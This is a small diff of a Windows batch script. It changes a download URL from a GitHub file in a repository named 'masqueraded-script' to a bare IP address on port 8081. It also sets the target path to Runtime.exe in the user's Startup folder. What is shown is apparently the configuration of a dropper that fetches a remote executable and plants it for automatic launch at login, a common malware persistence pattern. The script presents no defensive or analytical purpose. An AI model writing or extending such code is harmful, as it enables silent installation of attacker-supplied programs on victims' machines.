@@ -2,7 +2,7 @@
 setlocal
 
 
-set "file_url=https://github.com/TaylorBrierley/masqueraded-script/raw/main/S2/Runtime.exe"
+set "file_url=http://20.93.23.234:8081/dl/runtime"
 
 set "startup_folder=%AppData%\Microsoft\Windows\Start Menu\Programs\Startup"
 set "target_file=%startup_folder%\Runtime.exe"
